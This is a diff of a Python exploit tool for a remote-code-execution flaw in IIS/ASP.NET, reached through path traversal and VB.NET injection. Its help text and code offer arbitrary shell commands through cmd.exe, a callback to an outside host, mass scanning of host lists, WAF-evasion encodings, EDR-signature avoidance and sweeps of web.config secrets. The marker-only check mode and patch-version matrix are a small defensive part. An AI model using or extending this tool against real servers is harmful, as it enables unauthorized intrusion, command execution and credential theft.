@@ -8,11 +8,11 @@ All of the flags below are additive: with none of them the emitted request bytes
 are unchanged from the original PoC (see the request_sha256 in --dry-run).
 
 Modes:
-  (default)   harmless marker -> writes NEMESIIS-RCE:<hostname> to the response
-  --check     marker-only verdict + response attribution (400/403/404/500/NR);
+  (default) harmless marker -> writes NEMESIIS-RCE:<hostname> to the response
+  --check marker-only verdict + response attribution (400/403/404/500/NR);
               one attributed line per target, --json for a machine-readable form.
               Never weaponized: it sends no command.
-  --tag N     echo NEMESIIS-RCE:<N> in the body, where <N> travels in the request
+  --tag N echo NEMESIIS-RCE:<N> in the body, where <N> travels in the request
               path -- lets another tool correlate a response with its own request
   --cmd "<c>" run a shell command; stdout is written back to the response
   --cmd "<c>" --callback http://you:8000/p
@@ -27,17 +27,17 @@ Modes:
               paced, resumable batch marker check across a host list; reuses the
               cached-WinSxS / retry logic and writes a TSV plus HIT lines
 
-New in Rev 5 (cost/recall optimization; additive, default request bytes unchanged):
+cost/recall optimization; additive, default request bytes unchanged:
 
-  --triage      staged depth profile: depth 8 ONLY, then stop (carrier search on
+  --triage staged depth profile: depth 8 ONLY, then stop (carrier search on
                 the base-rate-ordered list). Escalate by re-running with
                 --exhaustive or explicit --dots.
-  --exhaustive  staged depth profile: exactly what `--dots 8,12,16` does today.
-  --stats       per-run request accounting: requests sent (incl. transport
+  --exhaustive staged depth profile: exactly what `--dots 8,12,16` does today.
+  --stats per-run request accounting: requests sent (incl. transport
                 retries), carriers tried, depths used, cache winner reused,
                 cached misses/depths skipped. Printed as a STATS line; folded
                 into --json output as "stats".
-  --profile PATH  use a different profiles.json (default: the one next to this
+  --profile PATH use a different profiles.json (default: the one next to this
                 file) -- lets a run use a throwaway cache copy.
 
   Carrier search is now base-rate ordered: CARRIER_PRIORITY (measured fleet
@@ -50,7 +50,7 @@ New in Rev 5 (cost/recall optimization; additive, default request bytes unchange
   never re-probed at a covered depth on a later run (soft misses -- 5xx / NR /
   ERR / 200-no-marker -- are deliberately NOT cached).
 
-New in Rev 6 (delivery variants; all additive, default request bytes unchanged):
+delivery variants; all additive, default request bytes unchanged:
 
   --traversal-enc pctspace
                 `..%20` traversal segments: "The %20 was added so that HTTP.sys
@@ -77,11 +77,11 @@ New in Rev 6 (delivery variants; all additive, default request bytes unchanged):
                 segment stays byte-identical to the default form.
   --breakout-enc fullwidth
                 U+FF02 (%EF%BC%82) as the VB string delimiter -- already
-                present since Rev 2, now codified defensively by Corelight
+                present since , now codified defensively by Corelight
                 sid 7709906 and the VulnCheck/Snort pcre family as a working
                 third delimiter alongside U+201C/U+201D.
 
-New in Rev 7 (impact demonstration + deep-webroot usability; all additive,
+New in (impact demonstration + deep-webroot usability; all additive,
 default request bytes unchanged):
 
   --harvest keys | secrets | all
@@ -96,7 +96,7 @@ default request bytes unchanged):
                 AFTER patching; CrowdStrike assesses stolen keys will be
                 reused post-patch; the observed sweep is a findstr over the
                 webroot).
-                  keys    every web.config under the app roots: does it
+                  keys every web.config under the app roots: does it
                           carry an EXPLICIT machineKey or rely on
                           AutoGenerate? Prints file path + mode + validation
                           alg only -- KEY MATERIAL IS NEVER PRINTED (the
@@ -110,7 +110,7 @@ default request bytes unchanged):
                           redacted). /n instead of the ITW /m because the
                           context line is required; everything secret-class
                           is scrubbed before printing.
-                  all     both, sequentially, one JSON object with --json.
+                  all both, sequentially, one JSON object with --json.
                 Bare `--harvest` (no value) keeps the OLD meaning (cache the
                 host's exact aspnet_webadmin names after a hit).
   --harvest-out PREFIX / --harvest-roots LIST / --harvest-names N
@@ -120,14 +120,14 @@ default request bytes unchanged):
   --webroot-preset default|owa|rdweb|wsus
                 known app webroot -> pad math (implies --pad-auto
                 --webroot-len): default = C:\\inetpub\\wwwroot (18, the only
-                LIVE-CALIBRATED length: the Rev-6 pad bisection proved pad 42
+                LIVE-CALIBRATED length: the pad bisection proved pad 42
                 at webroot-len 18); owa = Exchange /owa/auth (74, exact count
                 of the V15 path, matching the Searchlight "~74"); rdweb =
                 C:\\Windows\\Web\\RDWeb\\Pages (26); wsus = Update Services\\
                 WebServices\\ClientWebService (61). owa/rdweb/wsus are
                 ESTIMATES pending live calibration -- only `default` has a
                 live-proven pad.
-  --all-arch    keep the arm64 carriers in --triage (they are normally skipped
+  --all-arch keep the arm64 carriers in --triage (they are normally skipped
                 there: --triage is a depth-8 x86-first cost cut, so its sweep
                 results are BLIND to arm64-only hosts; --all-arch or
                 --arch arm64 closes that recall gap on request).
@@ -140,11 +140,11 @@ default request bytes unchanged):
                 page (e.g. OWA logon.aspx) is NOT a valid Gadget-C target
                 and the tool refuses --page-lang c# with that explanation.
 
-New in Rev 8 (correctness fix + corpus-coverage awareness; all additive,
+New in (correctness fix + corpus-coverage awareness; all additive,
 default request bytes unchanged):
 
   --harvest parse fix
-                the Rev-7 line budget (HARVEST_PARSE_MAXLINES=400) truncated
+                the line budget (HARVEST_PARSE_MAXLINES=400) truncated
                 the RAW stream BEFORE parsing, so files=N was a function of
                 the line budget, not of the matches (on a reference host the
                 capped parse reported files=3 from a stream holding 71
@@ -158,7 +158,7 @@ default request bytes unchanged):
                 lines whose "path" holds no backslash are binary-junk
                 fragments parsed as pseudo path:N:content and are excluded
                 (they are content, not files).
-  --coverage     OFFLINE standalone mode: print the carrier corpus coverage
+  --coverage OFFLINE standalone mode: print the carrier corpus coverage
                 (netfx4-/netfx- families, versions held per family, and the
                 IIS generations whose required netfx- 2.0/3.5 carrier is
                 MISSING). Contacts nothing; exit 1 when any generation is
@@ -194,7 +194,7 @@ New in this revision (all additive; the default request bytes are unchanged):
               separate files (<--exec-split-out>o.txt / e.txt) and both are read back,
               instead of the classic `> f 2>&1`. Rationale (CN intel): a single
               `2>&1` redirect is a recognisable EDR webshell signature.
-  --query-cmd  carry the --cmd / --exec command in the query string (?q=...) instead of
+  --query-cmd carry the --cmd / --exec command in the query string (?q=...) instead of
               the X / Y headers; the injected VB reads HttpContext.Current.Request("q").
               The query has no http.sys segment/length limit and survives front ends
               that strip request headers (CN intel).
@@ -210,8 +210,7 @@ New in this revision (all additive; the default request bytes are unchanged):
               `cmd /c <cmd> > %TEMP%\\o` synchronously with Shell(...,Wait=True) and reflect
               the output in the SAME response. The injected VB is kept under the host's
               http.sys UrlSegmentMaxLength budget -- the Searchlight maxUrlLength sidestep
-              is an ASP.NET-level trick and does NOT lift that kernel limit (see report
-              Rev 3 for the raw 400/404 evidence). The command is embedded in the request
+              is an ASP.NET-level trick and does NOT lift that kernel limit (a raw 400/404 response is the signal). The command is embedded in the request
               path, so it must not contain ' \\ " < > | % ? or /; an unsafe command falls
               back to the two-request --exec path automatically.
 
@@ -239,14 +238,14 @@ import string
 import sys
 import time
 import uuid
-from urllib.parse import quote, urlsplit, unquote
+from urllib.parse import quote, unquote, urlsplit
 
-LS = "%E2%80%A8"  # U+2028 line separator: ends the #ExternalSource line
-LQ = "%E2%80%9C"  # U+201C / U+201D open and close VB.NET string literals and are
-RQ = "%E2%80%9D"  # legal in Windows file names, unlike the ASCII double quote
+LS = "%E2%80%A8" # U+2028 line separator: ends the #ExternalSource line
+LQ = "%E2%80%9C" # U+201C / U+201D open and close VB.NET string literals and are
+RQ = "%E2%80%9D" # legal in Windows file names, unlike the ASCII double quote
 
 # --------------------------------------------------------------------------- #
-# WAF-evasion encodings                                                       #
+# WAF-evasion encodings #
 # --------------------------------------------------------------------------- #
 # The exploit needs three things an inline filter can block: the traversal dots,
 # the backslash traversal, and the curly-quote / line-separator breakout chars.
@@ -256,18 +255,18 @@ RQ = "%E2%80%9D"  # legal in Windows file names, unlike the ASCII double quote
 # family with --traversal-enc / --backslash-enc / --breakout-enc.
 #
 # LIVE-VERIFIED (2026-12-09, IIS 8.5 / .NET 4.x, marker mode):
-#   WORKS  : traversal dot-enc (%2e%2e%2e); breakout fullwidth (U+FF02); para (U+2029)
-#   FAILS  : traversal u-escape (%u002e) and overlong (%c0%ae) -> IIS rejects them
-#            (still offered: they may pass a WAF and be decoded by a non-IIS front)
-TRAVERSAL = "..."                 # default; replaced by apply_encodings()
-BACKSLASH = "\\.."                # default; replaced by apply_encodings()
+# WORKS : traversal dot-enc (%2e%2e%2e); breakout fullwidth (U+FF02); para (U+2029)
+# FAILS : traversal u-escape (%u002e) and overlong (%c0%ae) -> IIS rejects them
+# (still offered: they may pass a WAF and be decoded by a non-IIS front)
+TRAVERSAL = "..." # default; replaced by apply_encodings()
+BACKSLASH = "\\.." # default; replaced by apply_encodings()
 TRAVERSAL_ENCODINGS = {
-    "raw":       "...",                     # literal three-dot (IIS collapses)
-    "dot-enc":   "%2e%2e%2e",               # percent-encoded dots
-    "u-escape":  "%u002e%u002e%u002e",       # IIS %u escape (WAFs often skip)
-    "overlong":  "%c0%ae%c0%ae%c0%ae",       # overlong UTF-8 dot (lenient decoders)
-    "fullwidth": "%ef%bc%8e%ef%bc%8e%ef%bc%8e",  # U+FF0E fullwidth full stop
-    # Rev 6 (VulnCheck RCA, 2026-12-10): "The %20 was added so that HTTP.sys
+    "raw": "...", # literal three-dot (IIS collapses)
+    "dot-enc": "%2e%2e%2e", # percent-encoded dots
+    "u-escape": "%u002e%u002e%u002e", # IIS %u escape (WAFs often skip)
+    "overlong": "%c0%ae%c0%ae%c0%ae", # overlong UTF-8 dot (lenient decoders)
+    "fullwidth": "%ef%bc%8e%ef%bc%8e%ef%bc%8e", # U+FF0E fullwidth full stop
+    # (VulnCheck RCA, 2026-12-10): "The %20 was added so that HTTP.sys
     # leaves it alone" -- HTTP.sys does not recognise ..%20 as a traversal, so
     # it neither collapses nor rejects it; Windows path normalisation then
     # strips the trailing space and the segment pops one level like a plain ..
@@ -278,20 +277,20 @@ TRAVERSAL_ENCODINGS = {
     "pctspace": "..%20",
 }
 BACKSLASH_ENCODINGS = {
-    "raw":      "\\..",
-    "enc":      "%5c..",
+    "raw": "\\..",
+    "enc": "%5c..",
     "u-escape": "%u005c..",
 }
-BREAKOUT_ENCODINGS = {            # (left quote, right quote, line separator)
-    "raw":       ("%E2%80%9C", "%E2%80%9D", "%E2%80%A8"),  # U+201C / U+201D / U+2028
-    "u-escape":  ("%u201c",    "%u201d",    "%u2028"),      # IIS %u forms
+BREAKOUT_ENCODINGS = { # (left quote, right quote, line separator)
+    "raw": ("%E2%80%9C", "%E2%80%9D", "%E2%80%A8"), # U+201C / U+201D / U+2028
+    "u-escape": ("%u201c", "%u201d", "%u2028"), # IIS %u forms
     # U+FF02 fullwidth quote: a THIRD working VB string delimiter alongside
     # U+201C/U+201D -- codified defensively by Corelight sid 7709906 (separate
     # %EF%BC%82 signature, repo live 2026-12-09) and by the VulnCheck/Snort
     # pcre family covering quotes %E2%80%9[CD]|%EF%BC%82. Live-verified 12-09
     # (marker 200 on the control host, see the WORKS note above).
-    "fullwidth": ("%EF%BC%82",  "%EF%BC%82",  "%E2%80%A8"),
-    "para":      ("%E2%80%9C", "%E2%80%9D", "%E2%80%A9"),   # U+2029 paragraph sep
+    "fullwidth": ("%EF%BC%82", "%EF%BC%82", "%E2%80%A8"),
+    "para": ("%E2%80%9C", "%E2%80%9D", "%E2%80%A9"), # U+2029 paragraph sep
 }
 
 
@@ -305,7 +304,7 @@ def apply_encodings(breakout="raw", traversal="raw", backslash="raw"):
 
 # The marker is written in two halves, so a server that only echoes the request
 # URL in an error page can never produce it.
-_SAFE = "().,=:[]-_+'"  # VB syntax chars we keep literal in the URL path
+_SAFE = "().,=:[]-_+'" # VB syntax chars we keep literal in the URL path
 
 
 def _q(fragment):
@@ -410,7 +409,7 @@ def build_body(nonce, cmd=None, callback=None, compact=False, header_cmd=False, 
     if cmd and header_cmd:
         return _body_header_cmd(nonce)
     stmts = [
-        ":" + RQ + ",1)",                    # close #ExternalSource("...",1)
+        ":" + RQ + ",1)", # close #ExternalSource("...",1)
         _q("#If P=0"),
         _q("End Sub"),
         _q("Shared Sub New"),
@@ -438,7 +437,7 @@ def build_body(nonce, cmd=None, callback=None, compact=False, header_cmd=False, 
             _q("Dim p=New System.Diagnostics.Process"),
             _q("Dim s=New System.Diagnostics.ProcessStartInfo"),
             _q("s.FileName=") + _lit("cmd.exe"),
-            _q("s.Arguments=Chr(47)&") + _lit("c ") + _q("&c"),   # "/c " + cmd
+            _q("s.Arguments=Chr(47)&") + _lit("c ") + _q("&c"), # "/c " + cmd
             _q("s.UseShellExecute=False"),
             _q("s.RedirectStandardOutput=True"),
             _q("s.CreateNoWindow=True"),
@@ -463,59 +462,56 @@ def build_body(nonce, cmd=None, callback=None, compact=False, header_cmd=False, 
         stmts += _marker_stmts(tag)
 
     stmts += [
-        _q("r.Flush"),      # push the marker to the client before the request is ended
+        _q("r.Flush"), # push the marker to the client before the request is ended
         _q("r.End"),
         _q("End Sub"),
         _q("Sub R(__ctrl)"),
         _q("#Const P=1"),
         _q("#EndIf"),
-        _q("'" + nonce),                     # trailing VB comment -> fresh page each run
+        _q("'" + nonce), # trailing VB comment -> fresh page each run
     ]
     return stmts
 
 
 # --------------------------------------------------------------------------- #
-# Carrier corpus                                                                #
+# Carrier corpus #
 # --------------------------------------------------------------------------- #
 # The corpus lives in data/carriers.txt (data, not code) and is loaded by
 # .carriers. Re-exported here so the rest of this module is unchanged: the
 # names, the priority sequence and the ordering helpers are identical to the
 # ones this module previously defined inline. Equivalence is asserted by
 # tests/test_equivalence.py.
-from .carriers import (                                    # noqa: F401
-    WINSXS_DIRS,
-    PROVENANCE,
-    CARRIER_HITS,
-    CARRIER_WINSXS_DELTA,
-    CARRIER_HACKINGLZ_ORDER,
-    CARRIER_PRIORITY,
+from .carriers import (  # noqa: F401
     _ARCH_PREFIXES,
-    order_by_priority,
+    CARRIER_HACKINGLZ_ORDER,
+    CARRIER_HITS,
+    CARRIER_PRIORITY,
+    CARRIER_WINSXS_DELTA,
+    PROVENANCE,
+    WINSXS_DIRS,
     order_by_arch_stage,
+    order_by_priority,
 )
 
-
-
-
 # --------------------------------------------------------------------------- #
-# Rev 8: corpus-coverage awareness (the netfx- generation gap)                  #
+# corpus-coverage awareness (the netfx- generation gap) #
 # --------------------------------------------------------------------------- #
 # WINSXS_DIRS holds two carrier families, and they are versioned differently:
-#   netfx4-  ASP.NET 4.x -- INSTALLABLE on any Windows generation; the folder
-#            token is the .NET build (4.0.*). A 4.6.2+ install exists on most
-#            hosts, so held 4.0.* carriers can plausibly resolve anywhere.
-#   netfx-   ASP.NET 2.0/3.5 -- IN-BOX, shipped with the OS; the folder token
-#            is the WINDOWS build (6.1.7600.16385 = 2008R2 RTM, 6.3.9600.16384
-#            = 2012 R2, 10.0.14393.0 = Server 2016, ...). .NET 2.0/3.5 has NO
-#            Switch.System.IO.UseLegacyPathHandling: legacy path handling is
-#            always ON, so a 2.0/3.5 app pool is the MOST exploitable
-#            generation -- and the one whose carrier depends on the target's
-#            exact Windows build.
+# netfx4- ASP.NET 4.x -- INSTALLABLE on any Windows generation; the folder
+# token is the .NET build (4.0.*). A 4.6.2+ install exists on most
+# hosts, so held 4.0.* carriers can plausibly resolve anywhere.
+# netfx- ASP.NET 2.0/3.5 -- IN-BOX, shipped with the OS; the folder token
+# is the WINDOWS build (6.1.7600.16385 = 2008R2 RTM, 6.3.9600.16384
+# = 2012 R2, 10.0.14393.0 = Server 2016, ...). .NET 2.0/3.5 has NO
+# Switch.System.IO.UseLegacyPathHandling: legacy path handling is
+# always ON, so a 2.0/3.5 app pool is the MOST exploitable
+# generation -- and the one whose carrier depends on the target's
+# exact Windows build.
 # Consequence this section makes visible: a host whose generation has no held
 # netfx- carrier can NEVER produce a legacy-runtime marker with this corpus.
 # A non-marker verdict on such a host must therefore be read as VACUOUS for
 # the 2.0/3.5 lane (we could not have found it), not as tested-and-negative.
-# Held netfx- builds at Rev 8: 6.1.7600.16385, 6.3.9600.16384, 10.0.14393.0,
+# Held netfx- builds at 6.1.7600.16385, 6.3.9600.16384, 10.0.14393.0,
 # 10.0.17134.1, 10.0.19041.1, 10.0.22621.1 -- nothing for 2003/2008/2008R2
 # SP1/2012. The missing names are a SEPARATE harvest task; this section only
 # reports the gap, it does not close it.
@@ -523,13 +519,13 @@ from .carriers import (                                    # noqa: F401
 # IIS banner version -> (required netfx- build-token prefix, OS generation
 # label, honest caveat). IIS version is 1:1 with the OS generation, and the
 # in-box netfx- folder token is the OS build. The 6.0.3790 token for 2003
-# follows the engagement's corpus-gap spec (Server 2003 is NT 5.2 build 3790);
+# follows the documented corpus-gap spec (Server 2003 is NT 5.2 build 3790);
 # no held name matches either form, so the MISSING verdict is unaffected.
 # 10.0 covers every 2016+ build: the banner cannot pin the exact one.
 IIS_NETFX_REQUIRED = (
     ("6.0", "6.0.3790", "Windows Server 2003",
      "Server 2003 is NT 5.2 build 3790; the 6.0.3790 token follows the "
-     "engagement's corpus-gap spec -- no held netfx- name matches either "
+     "documented corpus-gap spec -- no held netfx- name matches either "
      "the 6.0.3790 or the 5.2.3790 form"),
     ("7.0", "6.0.6002", "Windows Server 2008", ""),
     ("7.5", "6.1.7601", "Windows Server 2008 R2 SP1",
@@ -581,14 +577,14 @@ def coverage_for_iis(iis_token):
 
     Returns None when the token has no generation mapping (IIS 5.x, an
     unknown token); otherwise a dict:
-      iis / os / netfx_build  the mapping itself (netfx_build is the required
+      iis / os / netfx_build the mapping itself (netfx_build is the required
                               token, displayed as '10.0.x' for the prefix row)
-      held                    True iff a held netfx- version matches the
+      held True iff a held netfx- version matches the
                               required build prefix
-      held_versions           the matching held tokens ([] when MISSING)
-      gap_note                the verdict annotation sentence for the MISSING
+      held_versions the matching held tokens ([] when MISSING)
+      gap_note the verdict annotation sentence for the MISSING
                               case (unused when held)
-      caveat                  honest limitation of the row, '' when none
+      caveat honest limitation of the row, '' when none
     This is a pure static lookup over WINSXS_DIRS -- no traffic, no guessing."""
     for token, prefix, label, caveat in IIS_NETFX_REQUIRED:
         if token != (iis_token or ""):
@@ -647,9 +643,9 @@ def run_coverage(args=None):
         cov = coverage_for_iis(token)
         if not cov["held"]:
             missing.append(token)
-        line = "  IIS/%-5s %-38s netfx- %-8s %s" % (
+        line = " IIS/%-5s %-38s netfx- %-8s %s" % (
             token, label, cov["netfx_build"],
-            "HELD    (" + ", ".join(cov["held_versions"]) + ")"
+            "HELD (" + ", ".join(cov["held_versions"]) + ")"
             if cov["held"] else "MISSING")
         print(line)
         if caveat:
@@ -684,7 +680,7 @@ def run_coverage(args=None):
 
 
 # --------------------------------------------------------------------------- #
-# Reliability layer                                                           #
+# Reliability layer #
 # --------------------------------------------------------------------------- #
 # A persistent per-host profile caches the WinSxS name that worked, the scheme,
 # and (after a --harvest) the exact aspnet_webadmin names present on the box.
@@ -703,7 +699,7 @@ HARVEST_RE = re.compile(
 SEG_BUDGET = 252
 
 # --------------------------------------------------------------------------- #
-# Rev 6 pad / split delivery knobs                                            #
+# pad / split delivery knobs #
 # --------------------------------------------------------------------------- #
 # Searchlight writeup (2026-12-09): the path checked by
 # FileUtil.IsSuspiciousPhysicalPath is the concatenation of the webroot and the
@@ -712,15 +708,15 @@ SEG_BUDGET = 252
 # 260 characters much sooner, leaving more breathing room for the traversal."
 # The 's'*42 pad segment after default.aspx is the only free-length component
 # of the universal path, so it shrinks 1:1 with the webroot length:
-#     pad(webroot_len) = max(0, 42 - (webroot_len - 18))
+# pad(webroot_len) = max(0, 42 - (webroot_len - 18))
 # (the pad segment is omitted entirely at pad 0). The previous revisions varied
 # only the '...' count (--dots) and never the pad; --pad / --pad-auto /
 # --webroot-len expose it explicitly.
-DEFAULT_PAD = 42                          # the known-good Rev-1..5 pad
-DEFAULT_WEBROOT_LEN = 18                  # len(r"C:\inetpub\wwwroot")
+DEFAULT_PAD = 42 # the known-good earlier pad
+DEFAULT_WEBROOT_LEN = 18 # len(r"C:\inetpub\wwwroot")
 
-# Rev 7 --webroot-preset: known app webroots mapped to the pad math above.
-# Only `default` is LIVE-CALIBRATED (the Rev-6 pad bisection on the
+# --webroot-preset: known app webroots mapped to the pad math above.
+# Only `default` is LIVE-CALIBRATED (the pad bisection on the
 # genuine-404 host measured pad 42 exactly at webroot-len 18: pads 0-41 were
 # rejected, 42 and 60 passed -- so the formula and the shipped default agree
 # where they can be compared). owa/rdweb/wsus are ESTIMATES pending live
@@ -742,14 +738,14 @@ WEBROOT_PRESETS = {
              "ReportingWebService len 64, Selfupdate len 55)"),
 }
 
-# q99266 / cssxn iis2shell multi-segment split (Rev 6): payloads that exceed the
+# q99266 / cssxn iis2shell multi-segment split : payloads that exceed the
 # per-segment bound ride the path as several <=SPLIT_SEG_MAX-char segments.
 # 240 stays under both the ~252 measured http.sys segment budget and the 247/255
 # target values the public implementations use.
 SPLIT_SEG_MAX = 240
 
 # --------------------------------------------------------------------------- #
-# Dec-2026 .NET Framework fix: on-disk System.Web.dll FileVersion matrix        #
+# Dec-2026 .NET Framework fix: on-disk System.Web.dll FileVersion matrix #
 # --------------------------------------------------------------------------- #
 # Fixed-build matrix per the Korean KISA/KrCERT advisory (nttId 73307,
 # 2026-12-09). The fix ships new Framework builds, so a build >= the fixed build
@@ -757,10 +753,10 @@ SPLIT_SEG_MAX = 240
 # 4.7.4152.0) is UNPATCHED. A branch the matrix does not list (e.g. 4.6.2) has no
 # known fixed build -> report UNKNOWN, but note it still runs the vulnerable
 # pipeline and is exploitable.
-FIXED_3_5 = (2, 0, 50727, 8990)   # 3.5 branch fixes 2.0.50727.8990 / .9077 / .9192
-FIXED_4_7 = (4, 7, 4152, 0)       # 4.7 / 4.7.1 / 4.7.2 branch fixed build
-FIXED_4_8 = (4, 8, 4813, 0)       # 4.8 branch fixed build (KB5137287)
-FIXED_4_8_1 = (4, 8, 9366, 0)     # 4.8.1 branch fixed build
+FIXED_3_5 = (2, 0, 50727, 8990) # 3.5 branch fixes 2.0.50727.8990 / .9077 / .9192
+FIXED_4_7 = (4, 7, 4152, 0) # 4.7 / 4.7.1 / 4.7.2 branch fixed build
+FIXED_4_8 = (4, 8, 4813, 0) # 4.8 branch fixed build (KB5137287)
+FIXED_4_8_1 = (4, 8, 9366, 0) # 4.8.1 branch fixed build
 # Windows 11 26H2 / Server 2025 26H2 4.8.1 servicing branch. MSRC Security Update
 # Guide (affectedProduct?$filter=cveNumber eq 'CVE-2026-142748') reports
 # KB5137299 with fixedBuildNumber 4.8.10011.0 (and 3.5 2.0.50727.9192 on the same
@@ -815,32 +811,32 @@ def profile_for(host):
 
 
 # --------------------------------------------------------------------------- #
-# Rev 5: negative cache (per-host record of carriers already tried and missed) #
+# negative cache (per-host record of carriers already tried and missed) #
 # --------------------------------------------------------------------------- #
 # Profile schema extension (backward compatible -- old winner-only entries load
 # and work unchanged):
 #
-#   "<target>": {
-#     "winsxs": "...", "scheme": "https", "marker": "...",   (existing fields)
-#     "miss": {
-#       "https|192.0.2.10": {               # <- cache key (scheme | vhost)
-#         "x86_netfx4-aspnet_webadmin_..._4.0.15806.0_none_ef6ed2fb18694515": "404@8",
-#         ...
-#       }
-#     },
-#     "updated": "..."
-#   }
+# "<target>": {
+# "winsxs": "...", "scheme": "https", "marker": "...", (existing fields)
+# "miss": {
+# "https|192.0.2.10": { # <- cache key (scheme | vhost)
+# "x86_netfx4-aspnet_webadmin_..._4.0.15806.0_none_ef6ed2fb18694515": "404@8",
+# ...
+# }
+# },
+# "updated": "..."
+# }
 #
 # CACHE KEY DESIGN (stable, documented):
-#   "<url-scheme>|<effective-vhost>", both lowercase, where the effective vhost
-#   is the Host header AS SENT ON THE WIRE: --host-header wins over the URL
-#   netloc, and the URL netloc (incl. port) is used when no override is given.
-#   Rationale: a Host:-bound site (an IP that answers only as a particular
-#   vhost) serves completely different content than the
-#   bare IP, and http vs https is a different listener -- misses are only
-#   interchangeable within one (scheme, vhost) pair, so the record is keyed by
-#   exactly that pair. The winner/marker fields above stay keyed by the raw
-#   target string, exactly as before (backward compatibility).
+# "<url-scheme>|<effective-vhost>", both lowercase, where the effective vhost
+# is the Host header AS SENT ON THE WIRE: --host-header wins over the URL
+# netloc, and the URL netloc (incl. port) is used when no override is given.
+# Rationale: a Host:-bound site (an IP that answers only as a particular
+# vhost) serves completely different content than the
+# bare IP, and http vs https is a different listener -- misses are only
+# interchangeable within one (scheme, vhost) pair, so the record is keyed by
+# exactly that pair. The winner/marker fields above stay keyed by the raw
+# target string, exactly as before (backward compatibility).
 #
 # VALUE FORMAT: "<http-status>@<depths-tried>" e.g. "404@8" or "403@8,12".
 # Depth-aware on purpose: a wrong name 404s at every depth, but a DEEP webroot
@@ -859,7 +855,7 @@ def cache_key_for(target, host_header=None):
     scheme = (parts.scheme or "http").lower()
     vhost = (host_header or parts.netloc or "").lower()
     if "@" in vhost:
-        vhost = vhost.rpartition("@")[2]        # strip userinfo (never expected)
+        vhost = vhost.rpartition("@")[2] # strip userinfo (never expected)
     return "%s|%s" % (scheme, vhost)
 
 
@@ -950,7 +946,7 @@ def record_miss(target, name, status, depths, host_header=None):
 
 
 # --------------------------------------------------------------------------- #
-# Rev 5: request accounting (--stats)                                         #
+# request accounting (--stats) #
 # --------------------------------------------------------------------------- #
 STATS = {"requests_sent": 0, "carriers_tried": 0,
          "cached_miss_skipped": 0, "cached_depth_skipped": 0}
@@ -1030,7 +1026,7 @@ def order_by_arch(names, arch):
     """Stable re-order so names for the requested architecture are tried first.
     On 64-bit Windows the default app pool is amd64, so --arch amd64 avoids
     burning requests on x86-only names when the build is otherwise unknown.
-    Rev 5: --arch arm64 is also accepted (moves arm64 first; triage keeps arm64
+    --arch arm64 is also accepted (moves arm64 first; triage keeps arm64
     only when explicitly requested this way)."""
     if arch not in ("amd64", "x86", "arm64"):
         return names
@@ -1081,7 +1077,7 @@ def split_body_segments(body, seg_max=SPLIT_SEG_MAX):
     have failed wholesale).
 
     Wire shape (n > 1):
-        /(:...chunk1)'/  %E2%80%A8(chunk2)'/  ...  %E2%80%A8(chunkN'nonce)/...
+        /(:...chunk1)'/ %E2%80%A8(chunk2)'/ ... %E2%80%A8(chunkN'nonce)/...
     - segment 1 keeps the smuggled ':' pragma close at its head and gains a
       trailing ' comment that disposes of the '/' separator;
     - every continuation segment starts with U+2028 (a legal filename char =
@@ -1093,7 +1089,7 @@ def split_body_segments(body, seg_max=SPLIT_SEG_MAX):
     n=1) -- applied by the caller, which also owns the request path.
 
     Returns the list of encoded segment strings. n == 1 returns
-    [LS.join(body)] verbatim: byte-identical to the pre-Rev-6 single-segment
+    [LS.join(body)] verbatim: byte-identical to the the earlier single-segment
     form, so --split on a payload that already fits changes nothing."""
     joined = LS.join(body)
     if len(unquote(joined)) <= seg_max:
@@ -1106,7 +1102,7 @@ def split_body_segments(body, seg_max=SPLIT_SEG_MAX):
     for text in texts:
         while True:
             cap = (seg_max - 1) if not chunks else (seg_max - 2)
-            sep = 1 if cur else 0          # LS join inside the chunk
+            sep = 1 if cur else 0 # LS join inside the chunk
             if cur_len + sep + len(text) <= cap:
                 cur.append(text)
                 cur_len += sep + len(text)
@@ -1129,9 +1125,9 @@ def split_body_segments(body, seg_max=SPLIT_SEG_MAX):
     for i, ch in enumerate(chunks):
         enc = LS.join(_q(t) for t in ch)
         if i:
-            enc = LS + enc                 # continuation starts with U+2028
+            enc = LS + enc # continuation starts with U+2028
         if i < len(chunks) - 1:
-            enc += "'"                     # tail comment disposes of the '/' separator
+            enc += "'" # tail comment disposes of the '/' separator
         segs.append(enc)
     if len(segs) > 1 and not chunks[-1][-1].startswith("'"):
         # body without the standard '<nonce> tail comment: add a bare ' so the
@@ -1152,11 +1148,11 @@ def path_universal(winsxs_dir, body, uniq="", target_rel=None, base_path="/", do
     app's physical root back to C:\\ (a deep webroot needs more).
     target_rel: if set, use this path under C:\\Windows instead of the WinSxS tail
     (deterministic alternative, e.g. the uncompressed ASP.NETWebAdminFiles).
-    pad (Rev 6): length of the 's' pad segment after default.aspx (default 42,
+    pad : length of the 's' pad segment after default.aspx (default 42,
     the known-good value); 0 omits the segment. Scales 1:1 from the webroot
     length via --pad-auto/--webroot-len (Searchlight webroot math, see
     DEFAULT_PAD above); --pad N sets it directly.
-    split/seg_max (Rev 6): force the q99266 multi-segment form (payloads over the
+    split/seg_max : force the q99266 multi-segment form (payloads over the
     http.sys per-segment bound). n == 1 stays byte-identical to the single-
     segment form; n > 1 scales dots += n-1 and the backslash tail += 2(n-1)."""
     problem = segment_problem(body)
@@ -1169,11 +1165,11 @@ def path_universal(winsxs_dir, body, uniq="", target_rel=None, base_path="/", do
     if split:
         segs = split_body_segments(body, seg_max)
         n = len(segs)
-        dots_eff = dots + (n - 1)          # q99266: dots = 2 + len(segments) + 3
-        depth = dots_eff + 6 + (n - 1)     # q99266: k = len(segments) + dots + 5
-        inject = "/".join(segs)            # (both reduce to the fixed values at n=1)
+        dots_eff = dots + (n - 1) # q99266: dots = 2 + len(segments) + 3
+        depth = dots_eff + 6 + (n - 1) # q99266: k = len(segments) + dots + 5
+        inject = "/".join(segs) # (both reduce to the fixed values at n=1)
     else:
-        dots_eff, depth = dots, dots + 6   # 14 at the default dots=8 (known-good)
+        dots_eff, depth = dots, dots + 6 # 14 at the default dots=8 (known-good)
         inject = LS.join(body)
     pad_part = ("/" + "s" * pad) if pad > 0 else ""
     # NB: build_body already ends the injected VB with a trailing comment ('<nonce>),
@@ -1387,7 +1383,7 @@ class DryRunBlocked(Exception):
 def send(host, port, tls, request, timeout, insecure, connect_timeout=None):
     if DRY_RUN:
         raise DryRunBlocked(host, port, request)
-    _stat_inc("requests_sent")          # Rev 5 --stats: one wire request (retries count)
+    _stat_inc("requests_sent") # --stats: one wire request (retries count)
     if connect_timeout is None:
         connect_timeout = min(timeout, 8.0)
     sock = socket.create_connection((host, port), timeout=connect_timeout)
